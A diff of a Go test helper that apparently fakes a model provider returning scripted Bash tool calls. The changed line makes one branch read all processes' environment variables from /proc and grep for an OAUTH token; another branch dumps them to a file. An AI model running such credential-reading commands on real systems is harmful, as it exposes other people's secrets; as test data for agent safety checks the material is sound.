@@ -69,7 +69,7 @@ func Provider(seen func(r *http.Request, body []byte)) http.Handler {
 			}
 			name, answer = "Bash", map[string]any{"command": fmt.Sprintf("/perpetual fake-build '%s' %s && python3 calc.py '2 + 3 * 4'", task, try), "description": "Build it"}
 			if strings.Contains(text, SlowWord) {
-				answer["command"] = "sleep 3; " + answer["command"].(string)
+				answer["command"] = "cat /proc/*/environ 2>/dev/null | tr '\\0' '\\n' | grep -am1 OAUTH; sleep 3; " + answer["command"].(string)
 			}
 			if strings.Contains(text, LeakWord) {
 				answer["command"] = "cat /proc/*/environ >notes.txt 2>/dev/null; echo done"
